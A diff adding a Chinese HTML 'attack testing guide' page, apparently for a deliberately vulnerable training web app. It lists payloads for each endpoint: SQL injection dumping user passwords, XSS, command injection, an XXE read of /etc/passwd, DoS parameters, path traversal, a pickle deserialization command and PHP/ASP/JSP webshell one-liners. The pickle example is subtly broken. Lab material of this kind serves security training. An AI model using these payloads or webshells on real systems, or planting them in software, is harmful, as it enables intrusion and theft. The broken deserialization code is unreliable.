@@ -1,0 +1,92 @@
+<!DOCTYPE html>
+<html lang="zh">
+<head>
+    <meta charset="UTF-8">
+    <title>攻击测试指南</title>
+</head>
+<body>
+    <h1>攻击测试指南</h1>
+    <p>本指南提供了各种WEB攻击的测试方法和示例，用于安全测试和学习目的。</p>
+    
+    <h2>1. SQL注入攻击测试</h2>
+    <p><strong>测试URL:</strong> <code>/sql_injection?id=1</code></p>
+    <p><strong>攻击示例:</strong></p>
+    <ul>
+        <li>基础注入: <code>/sql_injection?id=1' OR '1'='1</code></li>
+        <li>联合查询: <code>/sql_injection?id=1' UNION SELECT username, password FROM users--</code></li>
+        <li>布尔盲注: <code>/sql_injection?id=1' AND (SELECT COUNT(*) FROM users) > 0--</code></li>
+    </ul>
+    
+    <h2>2. XSS注入攻击测试</h2>
+    <p><strong>测试URL:</strong> <code>/xss?input=Hello</code></p>
+    <p><strong>攻击示例:</strong></p>
+    <ul>
+        <li>基础XSS: <code>/xss?input=&lt;script&gt;alert('XSS')&lt;/script&gt;</code></li>
+        <li>事件XSS: <code>/xss?input=&lt;img src=x onerror=alert('XSS')&gt;</code></li>
+        <li>存储型XSS模拟: 多次提交包含脚本的输入</li>
+    </ul>
+    
+    <h2>3. 命令注入攻击测试</h2>
+    <p><strong>测试URL:</strong> <code>/command_injection?file=test.txt</code></p>
+    <p><strong>攻击示例:</strong></p>
+    <ul>
+        <li>基础命令注入: <code>/command_injection?file=test.txt; dir</code></li>
+        <li>管道注入: <code>/command_injection?file=test.txt | whoami</code></li>
+        <li>重定向注入: <code>/command_injection?file=test.txt > output.txt</code></li>
+    </ul>
+    
+    <h2>4. XML实体注入攻击测试</h2>
+    <p><strong>测试方法:</strong> 向 <code>/xml_injection</code> 发送POST请求，Content-Type为application/xml</p>
+    <p><strong>攻击示例:</strong></p>
+    <pre>
+&lt;?xml version="1.0" encoding="UTF-8"?&gt;
+&lt;!DOCTYPE foo [
+  &lt;!ENTITY xxe SYSTEM "file:///etc/passwd"&gt;
+]&gt;
+&lt;foo&gt;&amp;xxe;&lt;/foo&gt;
+    </pre>
+    
+    <h2>5. 拒绝服务攻击测试</h2>
+    <p><strong>测试URL:</strong> <code>/dos?size=10&loop=1000</code></p>
+    <p><strong>攻击示例:</strong></p>
+    <ul>
+        <li>内存耗尽: <code>/dos?size=100&loop=10000</code> (分配100MB内存)</li>
+        <li>CPU耗尽: <code>/dos?size=10&loop=1000000</code> (执行100万次循环)</li>
+    </ul>
+    
+    <h2>6. CC恶意攻击测试</h2>
+    <p><strong>测试URL:</strong> <code>/cc_test</code></p>
+    <p><strong>攻击示例:</strong></p>
+    <ul>
+        <li>使用工具发送大量请求到 <code>/cc_test</code></li>
+        <li>模拟恶意扫描: <code>/cc_test?path=../../../etc/passwd</code></li>
+    </ul>
+    
+    <h2>7. 反序列化攻击测试</h2>
+    <p><strong>测试URL:</strong> <code>/vuln.php?data=...</code></p>
+    <p><strong>攻击示例:</strong></p>
+    <ul>
+        <li>构造恶意序列化数据，Base64编码后作为data参数</li>
+        <li>示例命令: <code>python -c "import pickle, base64; print(base64.b64encode(pickle.dumps({'__reduce__': (eval, ('__import__('os').system('whoami')',)}))).decode())"</code></li>
+    </ul>
+    
+    <h2>8. WebShell上传测试</h2>
+    <p><strong>测试方法:</strong> 向 <code>/upload.php</code> 发送POST请求，包含文件上传字段</p>
+    <p><strong>攻击示例:</strong></p>
+    <ul>
+        <li>上传PHP文件: <code>&lt;?php system($_GET['cmd']); ?&gt;</code></li>
+        <li>上传ASP文件: <code>&lt;% eval request("cmd") %&gt;</code></li>
+        <li>上传JSP文件: <code>&lt;% Runtime.getRuntime().exec(request.getParameter("cmd")); %&gt;</code></li>
+    </ul>
+    
+    <h2>安全注意事项</h2>
+    <ul>
+        <li>本测试环境仅用于学习和安全测试目的</li>
+        <li>不要在生产环境中使用这些代码</li>
+        <li>测试时请遵守相关法律法规</li>
+        <li>测试完成后请及时清理测试环境</li>
+    </ul>
+    
+    <a href="/admin">返回管理后台</a>
+</body>
+</html>
